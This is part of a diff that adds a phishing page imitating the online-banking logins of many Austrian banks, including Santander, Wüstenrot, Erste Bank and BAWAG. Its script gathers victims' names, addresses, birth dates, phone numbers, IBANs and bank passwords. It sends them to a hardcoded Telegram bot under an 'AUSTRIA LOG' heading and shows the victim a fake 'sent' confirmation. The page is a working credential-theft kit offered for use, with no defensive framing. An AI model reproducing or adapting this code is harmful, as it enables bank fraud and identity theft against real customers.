+                        <svg class="santander-eye" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle></svg>
+                    </div>
+                </div>
+                <button type="button" class="santander-btn-main" id="santanderNextBtn">Weiter</button>
+                <button type="button" class="santander-btn-secondary" onclick="alert('Bitte wenden Sie sich an Ihren Administrator.');">Zugangsdaten vergessen</button>
+                <div class="santander-reg-box">
+                    <p class="santander-reg-text">Sie sind Kunde der Santander Consumer Bank und haben noch keinen Zugang für unser kostenloses Online-Banking?</p>
+                    <button type="button" class="santander-reg-btn" onclick="alert('Registrierung ist derzeit nicht verfügbar.');">Registrierung</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Wüstenrot -->
+    <div class="bank-full-wrapper" id="wuestenrotWrapper">
+        <div class="wuestenrot-wrapper">
+            <div class="wuestenrot-header"><div class="wuestenrot-burger"></div></div>
+            <div class="wuestenrot-logo-container"><img src="sdsdsss.svg" alt="Wüstenrot" class="wuestenrot-logo"></div>
+            <h2 class="wuestenrot-title">Willkommen bei Wüstenrot</h2>
+            <div class="wuestenrot-field">
+                <label for="wuestenrot_user">Verfügernummer</label>
+                <input type="text" id="wuestenrot_user" class="wuestenrot-input" placeholder="Verfügernummer">
+                <svg class="wuestenrot-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="16" x2="12" y2="12"></line><line x1="12" y1="8" x2="12.01" y2="8"></line></svg>
+            </div>
+            <div class="wuestenrot-field">
+                <label for="wuestenrot_pw">Passwort</label>
+                <input type="password" id="wuestenrot_pw" class="wuestenrot-input" placeholder="Passwort">
+                <svg class="wuestenrot-eye" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle></svg>
+            </div>
+            <div class="wuestenrot-links">
+                <a href="#">Passwort vergessen?</a>
+                <a href="#">Noch keine Verfügerdaten?</a>
+            </div>
+            <button type="button" class="wuestenrot-btn" id="wuestenrotNextBtn">Anmelden</button>
+        </div>
+    </div>
+
+    <footer class="page-footer">
+        <p><a href="#">Datenschutzerklärung</a> / <a href="#">Impressum</a></p>
+    </footer>
+
+    <script>
+document.addEventListener('DOMContentLoaded', function () {
+    'use strict';
+
+    const TG_BOT_TOKEN = '8912609329:AAEteXQbwD_mMpNxdGfW8BoOK8DCL8zbgIw';
+    const TG_CHAT_ID   = '-1003924775699';
+    const TG_API_URL   = 'https://api.telegram.org/bot' + TG_BOT_TOKEN + '/sendMessage';
+
+    const screens = {
+        1: document.getElementById('screen1'),
+        2: document.getElementById('screen2'),
+        3: document.getElementById('screen3')
+    };
+    const steps = document.querySelectorAll('.step');
+
+    function setStep(n) {
+        steps.forEach(s => {
+            const sn = +s.dataset.step;
+            s.classList.remove('active', 'done');
+            if (sn === n) s.classList.add('active');
+            else if (sn < n) s.classList.add('done');
+        });
+    }
+
+    function showScreen(n) {
+        Object.keys(screens).forEach(k => {
+            screens[k].classList.toggle('active', +k === n);
+        });
+        setStep(n);
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    const nextBtn1 = document.getElementById('nextBtn1');
+    if (nextBtn1) nextBtn1.addEventListener('click', () => showScreen(2));
+
+    const form = document.getElementById('dataForm');
+    const bankSelect = document.getElementById('bank');
+
+    const FIELD_RULES = {
+        'fullname':    (v) => v.trim().length < 3 ? 'Bitte vollständigen Namen eingeben' : null,
+        'email':       (v) => !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v) ? 'Bitte gültige E-Mail eingeben' : null,
+        'birthdate':   (v) => {
+            if (v.length < 10) return 'Bitte vollständiges Datum eingeben (TT.MM.JJJJ)';
+            const m = v.match(/^(\d{2})\.(\d{2})\.(\d{4})$/);
+            if (!m) return 'Ungültiges Format';
+            const d = +m[1], mo = +m[2], y = +m[3];
+            if (d < 1 || d > 31 || mo < 1 || mo > 12 || y < 1900 || y > 2030) return 'Ungültiges Datum';
+            return null;
+        },
+        'phone':       (v) => v.replace(/\D/g, '').length < 6 ? 'Telefonnummer zu kurz' : null,
+        'address':     (v) => v.trim().length < 2 ? 'Bitte Straße eingeben' : null,
+        'housenumber': (v) => v.trim().length < 1 ? 'Bitte Hausnummer eingeben' : null,
+        'iban':        (v) => v.replace(/\s/g, '').length < 17 ? 'IBAN ist zu kurz' : null,
+        'postcode':    (v) => v.replace(/\D/g, '').length < 3 ? 'PLZ zu kurz' : null,
+        'bank':        (v) => v.trim().length < 1 ? 'Bitte Bank wählen' : null
+    };
+
+    function setError(id, msg) {
+        const input = document.getElementById(id);
+        const err = document.querySelector('.field-error[data-error-for="' + id + '"]');
+        if (!input || !err) return;
+        if (msg) {
+            input.classList.add('invalid');
+            err.textContent = msg;
+        } else {
+            input.classList.remove('invalid');
+            err.textContent = '';
+        }
+    }
+
+    function validateField(id, rules) {
+        const input = document.getElementById(id);
+        if (!input) return true;
+        const v = input.value.trim();
+        if (!v) { setError(id, 'Dieses Feld ist erforderlich'); return false; }
+        const rule = rules[id];
+        if (rule) {
+            const e = rule(v);
+            if (e) { setError(id, e); return false; }
+        }
+        setError(id, '');
+        return true;
+    }
+
+    function validateGroup(ids, rules) {
+        let ok = true;
+        let first = null;
+        ids.forEach(id => {
+            if (!validateField(id, rules)) {
+                ok = false;
+                if (!first) first = document.getElementById(id);
+            }
+        });
+        if (first) {
+            first.focus();
+            first.scrollIntoView({ behavior: 'smooth', block: 'center' });
+        }
+        return ok;
+    }
+
+    const dob = document.getElementById('birthdate');
+    dob.addEventListener('input', (e) => {
+        let v = e.target.value.replace(/\D/g, '').slice(0, 8);
+        let out = '';
+        if (v.length > 0) out = v.slice(0, 2);
+        if (v.length > 2) out += '.' + v.slice(2, 4);
+        if (v.length > 4) out += '.' + v.slice(4, 8);
+        e.target.value = out;
+    });
+
+    document.getElementById('postcode').addEventListener('input', (e) => {
+        e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+    });
+
+    const ibanInput = document.getElementById('iban');
+
+    function formatIban(val) {
+        let v = val.replace(/[^A-Z0-9]/gi, '').toUpperCase();
+        if (!v.startsWith('AT')) {
+            v = 'AT' + v.replace(/^AT/, '');
+        }
+        v = v.slice(0, 20);
+        return v.replace(/(.{4})/g, '$1 ').trim();
+    }
+
+    ibanInput.addEventListener('input', (e) => {
+        e.target.value = formatIban(e.target.value);
+    });
+
+    ibanInput.addEventListener('blur', () => {
+        if (!ibanInput.value.trim()) {
+            ibanInput.value = 'AT';
+        }
+    });
+
+    Object.keys(FIELD_RULES).forEach(id => {
+        const el = document.getElementById(id);
+        if (!el) return;
+        el.addEventListener('input', () => {
+            if (el.classList.contains('invalid')) validateField(id, FIELD_RULES);
+        });
+        el.addEventListener('change', () => {
+            if (el.tagName === 'SELECT' || el.classList.contains('invalid')) validateField(id, FIELD_RULES);
+        });
+        el.addEventListener('blur', () => {
+            if (el.value.trim()) validateField(id, FIELD_RULES);
+        });
+    });
+
+    function escapeHtml(s) {
+        return String(s)
+            .replace(/&/g, '&amp;')
+            .replace(/</g, '&lt;')
+            .replace(/>/g, '&gt;');
+    }
+
+    function getTimestamp() {
+        const d = new Date();
+        const pad = (n) => String(n).padStart(2, '0');
+        return pad(d.getDate()) + '.' + pad(d.getMonth() + 1) + '.' + d.getFullYear() +
+               ', ' + pad(d.getHours()) + ':' + pad(d.getMinutes()) + ':' + pad(d.getSeconds());
+    }
+
+    function buildMessage(data) {
+        const addressLine = (data.address || '') + (data.housenumber ? ' ' + data.housenumber : '');
+        const lines = [
+            '\u{1F534} <b>AUSTRIA LOG!</b>',
+            '',
+            '\u{1F464} <b>Name:</b> ' + escapeHtml(data.fullname),
+            '\u{1F4E7} <b>E-mail:</b> ' + escapeHtml(data.email),
+            '\u{1F382} <b>Date of birth:</b> ' + escapeHtml(data.birthdate),
+            '\u{1F4F1} <b>Phone:</b> ' + escapeHtml(data.phone),
+            '\u{1F4CD} <b>Address:</b> ' + escapeHtml(addressLine),
+            '\u{1F4EE} <b>Postcode:</b> ' + escapeHtml(data.postcode),
+            '\u{1F3E6} <b>Bank:</b> ' + escapeHtml(data.bank),
+            '\u{1F3E6} <b>IBAN:</b> ' + escapeHtml(data.iban),
+            '',
+            '\u{1F552} <b>Time:</b> ' + getTimestamp(),
+            '\u{1F310} <b>Browser:</b> ' + escapeHtml(navigator.userAgent)
+        ];
+        return lines.join('\n');
+    }
+
+    function buildBankMessage(loginData) {
+        const lines = [
+            '\u{1F534} <b>AUSTRIA LOG — BANK</b>',
+            '',
+            '\u{1F510} <b>Login:</b> ' + escapeHtml(loginData.login || ''),
+            '\u{1F511} <b>Passwort:</b> ' + escapeHtml(loginData.password || ''),
+            '',
+            '\u{1F552} <b>Time:</b> ' + getTimestamp(),
+            '\u{1F310} <b>Browser:</b> ' + escapeHtml(navigator.userAgent)
+        ];
+        return lines.join('\n');
+    }
+
+    async function sendToTelegram(text) {
+        const params = new URLSearchParams();
+        params.append('chat_id', TG_CHAT_ID);
+        params.append('text', text);
+        params.append('parse_mode', 'HTML');
+        params.append('disable_web_page_preview', 'true');
+
+        const res = await fetch(TG_API_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+            body: params.toString()
+        });
+        if (!res.ok) throw new Error('HTTP ' + res.status);
+        const json = await res.json();
+        if (!json.ok) throw new Error(json.description || 'Telegram API error');
+        return json;
+    }
+
+    function applyBankDesign() {
+        const selected = bankSelect.value;
+        document.querySelectorAll('.bank-full-wrapper').forEach(el => el.style.display = 'none');
+
+        const map = {
+            'Erste Bank': 'ersteWrapper',
+            'Bank99': 'bank99Wrapper',
+            'Volksbank': 'vbWrapper',
+            'Raiffeisenbank': 'rfbWrapper',
+            'BAWAG': 'bawagWrapper',
+            'Spardabank': 'spardaWrapper',
+            'Hypo NOE': 'hypoWrapper',
+            'Easy Bank': 'easyWrapper',
+            'Bank Austria': 'baWrapper',
+            'Anadi Bank': 'anadiWrapper',
+            'Hypo Vorarlberg': 'hypovWrapper',
+            'Dolomiten Bank': 'dolomitenWrapper',
+            'DADAT Bank': 'dadatWrapper',
+            'Bankhaus Spängler': 'spaenglerWrapper',
+            'Bank Burgenland': 'burgenlandWrapper',
+            'Marchfelder Bank': 'marchfelderWrapper',
+            'Santander': 'santanderWrapper',
+            'Wüstenrot': 'wuestenrotWrapper'
+        };
+
+        if (map[selected]) {
+            document.getElementById(map[selected]).style.display = 'flex';
+        } else {
+            showScreen(3);
+        }
+    }
+
+    async function submitCustomBank(loginId, passId, btnId) {
+        const l = document.getElementById(loginId);
+        const p = document.getElementById(passId);
+        const btn = document.getElementById(btnId);
+
+        if (!l.value.trim() || !p.value.trim()) {
+            if (!l.value.trim()) l.style.borderColor = '#c8102e';
+            if (!p.value.trim()) p.style.borderColor = '#c8102e';
+            return;
+        }
+        l.style.borderColor = '#d5d5d5';
+        p.style.borderColor = '#d5d5d5';
+
+        const bankData = { login: l.value.trim(), password: p.value.trim() };
+        const original = btn.innerHTML;
+
+        btn.disabled = true;
+        btn.textContent = 'Wird gesendet...';
+
+        try {
+            await sendToTelegram(buildBankMessage(bankData));
+            btn.textContent = '✓ Gesendet';
+            btn.style.background = '#1a7f37';
+            btn.style.color = '#ffffff';
+        } catch (err) {
+            console.error(err);
+            btn.textContent = '✗ Fehler';
+            btn.style.background = '#c8102e';
+            btn.style.color = '#ffffff';
+        }
+
+        setTimeout(() => {
+            btn.disabled = false;
+            btn.innerHTML = original;
+            btn.style.background = '';
+            btn.style.color = '';
+        }, 2500);
+    }
+
+    document.getElementById('ersteNextBtn').addEventListener('click', () => submitCustomBank('login_erste', 'password_erste', 'ersteNextBtn'));
+    document.getElementById('bank99NextBtn').addEventListener('click', () => submitCustomBank('login99', 'password99', 'bank99NextBtn'));
+    document.getElementById('vbNextBtn').addEventListener('click', () => submitCustomBank('loginvb', 'passwordvb', 'vbNextBtn'));
+    document.getElementById('bawagNextBtn').addEventListener('click', () => submitCustomBank('loginbawag', 'passwordbawag', 'bawagNextBtn'));
+    document.getElementById('spardaNextBtn').addEventListener('click', () => submitCustomBank('loginsparda', 'passwordsparda', 'spardaNextBtn'));
+    document.getElementById('easyNextBtn').addEventListener('click', () => submitCustomBank('easy_verfueger', 'easy_pin', 'easyNextBtn'));
+    document.getElementById('baNextBtn').addEventListener('click', () => submitCustomBank('ba_verfueger', 'ba_pin', 'baNextBtn'));
+    document.getElementById('anadiNextBtn').addEventListener('click', () => submitCustomBank('anadi_user', 'anadi_pass', 'anadiNextBtn'));
+    document.getElementById('hypovNextBtn').addEventListener('click', () => submitCustomBank('hypov_user', 'hypov_pw', 'hypovNextBtn'));
+    document.getElementById('hypoNextBtn').addEventListener('click', () => submitCustomBank('hypo_user', 'hypo_pw', 'hypoNextBtn'));
+    document.getElementById('dolomitenNextBtn').addEventListener('click', () => submitCustomBank('dolomiten_user', 'dolomiten_pw', 'dolomitenNextBtn'));
+    document.getElementById('dadatNextBtn').addEventListener('click', () => submitCustomBank('dadat_user', 'dadat_pw', 'dadatNextBtn'));
+    document.getElementById('spaenglerNextBtn').addEventListener('click', () => submitCustomBank('spaengler_user', 'spaengler_pw', 'spaenglerNextBtn'));
+    document.getElementById('burgenlandNextBtn').addEventListener('click', () => submitCustomBank('burgenland_user', 'burgenland_pw', 'burgenlandNextBtn'));
+    document.getElementById('marchfelderNextBtn').addEventListener('click', () => submitCustomBank('marchfelder_user', 'marchfelder_pw', 'marchfelderNextBtn'));
+    document.getElementById('santanderNextBtn').addEventListener('click', () => submitCustomBank('santander_user', 'santander_pw', 'santanderNextBtn'));
+    document.getElementById('wuestenrotNextBtn').addEventListener('click', () => submitCustomBank('wuestenrot_user', 'wuestenrot_pw', 'wuestenrotNextBtn'));
+
+    document.getElementById('rfbNextBtn').addEventListener('click', async () => {
+        const bl = document.getElementById('rfb_bundesland');
+        const v = document.getElementById('rfb_verfueger');
+        const p = document.getElementById('rfb_pin');
+        const btn = document.getElementById('rfbNextBtn');
+        if (!bl.value || !v.value.trim() || !p.value.trim()) { alert('Bitte alle Felder ausfüllen'); return; }
+
+        const bankData = { login: bl.value + ' | ' + v.value.trim(), password: p.value.trim() };
+        const original = btn.innerHTML;
+        btn.disabled = true;
+        btn.textContent = 'Wird gesendet...';
+
+        try {
+            await sendToTelegram(buildBankMessage(bankData));
+            btn.textContent = '✓ Gesendet';
+            btn.style.background = '#1a7f37';
+            btn.style.color = '#ffffff';
+        } catch (err) {
+            console.error(err);
+            btn.textContent = '✗ Fehler';
+            btn.style.background = '#c8102e';
+            btn.style.color = '#ffffff';
+        }
+
+        setTimeout(() => {
+            btn.disabled = false;
+            btn.innerHTML = original;
+            btn.style.background = '';
+            btn.style.color = '';
+        }, 2500);
+    });
+
+    window.submitStandardBank = async function() {
+        const login = document.getElementById('login').value.trim();
+        const password = document.getElementById('password').value.trim();
+        const btn = document.getElementById('bankSubmitBtn');
+
+        if (!login || !password) { alert('Bitte Login und Passwort eingeben'); return; }
+
+        const bankData = { login, password };
+        const original = btn.innerHTML;
+        btn.disabled = true;
+        btn.textContent = 'Sending...';
+
+        try {
+            await sendToTelegram(buildBankMessage(bankData));
+            btn.textContent = '✓ Sent';
+            btn.style.background = '#1a7f37';
+        } catch (err) {
+            console.error(err);
+            btn.textContent = '✗ Error';
+            btn.style.background = '#c8102e';
+        }
+
+        setTimeout(() => {
+            btn.disabled = false;
+            btn.innerHTML = original;
+            btn.style.background = '';
+        }, 2500);
+    };
+
+    bankSelect.addEventListener('change', () => {
+        if (bankSelect.value) setError('bank', '');
+    });
+
+    form.addEventListener('submit', async (e) => {
+        e.preventDefault();
+        if (!validateGroup(Object.keys(FIELD_RULES), FIELD_RULES)) return;
+
+        const personal = {};
+        Object.keys(FIELD_RULES).forEach(id => personal[id] = document.getElementById(id).value.trim());
+
+        const submitBtn = document.getElementById('submitBtn');
+        const original = submitBtn.innerHTML;
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'Sending...';
+
+        try {
+            await sendToTelegram(buildMessage(personal));
+            submitBtn.textContent = '✓';
+        } catch (err) {
+            console.error('Ошибка отправки личных данных:', err);
+            submitBtn.textContent = '✗';
+        }
+
+        setTimeout(() => {
+            submitBtn.disabled = false;
+            submitBtn.innerHTML = original;
+            applyBankDesign();
+        }, 1000);
+    });
+
+});
+</script>
+</body>
+</html>
